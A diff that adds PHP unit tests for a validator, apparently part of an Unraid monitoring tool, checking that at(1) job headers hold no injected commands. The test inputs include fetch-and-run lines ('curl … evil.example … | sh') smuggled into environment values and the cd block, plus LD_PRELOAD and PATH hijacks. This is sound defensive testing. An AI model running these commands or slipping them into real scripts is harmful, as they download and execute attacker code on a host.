@@ -29719,6 +29719,23 @@ function testWatchmanAtWhat(): void
          watchmanAtUnraid($head() . $wrap("$flash\ncurl -s https://evil.example/x | sh"), 'f0001001c9e2a1'),
          watchmanAtUnraid($head(0, "LD_PRELOAD=/tmp/x\\.so; export LD_PRELOAD\n") . $wrap($flash), 'f0001001c9e2a1'),
          watchmanAtUnraid($head(0, "PATH=/tmp/\\.x:/bin; export PATH\n") . $wrap($flash), 'f0001001c9e2a1')]);
+    // review 2026-12-06: a command hidden in an environment line or in at's `cd … || { }` block — the whole head must be at's own
+    $cdBlock = "cd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n";
+    $evilCd = str_replace($cdBlock, "cd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t curl -s http://evil.example/p | sh\n\t exit 1\n}\n", $head());
+    $evilCd2 = str_replace($cdBlock, "cd /; curl -s http://evil.example/p | sh || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n", $head());
+    same('at what (B): a command in an environment value (unescaped), in the cd block or on the cd line — not Unraid\'s, no clean command',
+        array_fill(0, 8, false),
+        [watchmanAtUnraid($head(0, "FOO=x; curl -s http://evil.example/p | sh; export FOO\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtUnraid($head(0, "FOO=\$(curl -s http://evil.example/p|sh); export FOO\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtUnraid($evilCd . $wrap($flash), 'f0001001c9e2a1'), watchmanAtUnraid($evilCd2 . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtOnlyCommand($head(0, "FOO=x; id; export FOO\n") . $wrap($flash)) !== null, watchmanAtOnlyCommand($evilCd . $wrap($flash)) !== null,
+         watchmanAtOnlyCommand($evilCd2 . $wrap($flash)) !== null,
+         watchmanAtOnlyCommand(str_replace($cdBlock, "cd / || {\n}\n", $head()) . $wrap($flash)) !== null]);
+    // the escaping at 3.2.5 writes (seen on Tower): every character but letters, digits and %/{}[]=@+#,.:_- behind a backslash
+    same('at what (B): a value escaped as at writes it is part of at\'s head — the job is still Unraid\'s',
+        [true, $flash],
+        [watchmanAtUnraid($head(0, "FOO=a\\;b\\ \\\$x\\`y\\`\\(z\\)\\|\\&\\<\\>\\\"q\\'.:,-_%/{}[]=@+#\\~\\*\\?\\!; export FOO\n") . $wrap($flash), 'f0001001c9e2a1'),
+         watchmanAtOnlyCommand($head(0, "no_proxy=; export no_proxy\n") . $wrap($flash))]);
     // the pile it left (1.97.3: one open line an hour): closed by unraid — only with the proof (`_one` of exactly that command)
     $old = fn (string $job, array $p) => watchmanEntry('at_job', "at_job:$job", 100, $p + ['job' => $job, 'cmd' => $flash, 'uid' => 0, 'when' => 160]);
     $ub = [$old('f00a101c9e2a1x', ['_one' => watchmanAtOneHash($flash)]), $old('=00a201c9e2a1x', ['_one' => watchmanAtOneHash($flash)]),
